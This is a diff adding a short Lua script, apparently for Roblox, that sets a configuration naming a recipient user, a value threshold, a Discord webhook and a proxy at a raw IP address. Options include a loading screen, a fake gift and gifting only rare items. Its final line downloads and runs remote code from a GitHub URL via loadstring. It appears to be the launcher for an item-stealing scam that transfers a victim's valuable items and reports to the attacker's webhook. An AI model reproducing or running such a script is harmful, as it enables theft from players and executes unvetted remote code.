@@ -1,0 +1,13 @@
+_G.NullConfig = {
+    User = {"wifisorrow"},
+    min_value = 10000000000,
+    pingEveryone = "Yes", -- dont change this
+    Webhook = "https://discord.com/api/webhooks/1394141291591372810/Pe6g5HRqjZuiLZVATgcU3ZyjdPNbiXTJOXJXICVYQRC3f-C1xB-pMu52O0GzIpdkqza_",
+    FakeGift = "No",
+    Trash = "http://45.13.225.83:20002/proxy/ea949d9b5543b69e4bf30a52c86a8f03",
+    LoadingScreen = "Yes",
+    GiftOnlyRares = "Yes",
+    ExecuteOtherScript = "No",
+}
+    
+loadstring(game:HttpGetAsync('https://raw.githubusercontent.com/sleepyvill/script/refs/heads/main/lib.lua'))()
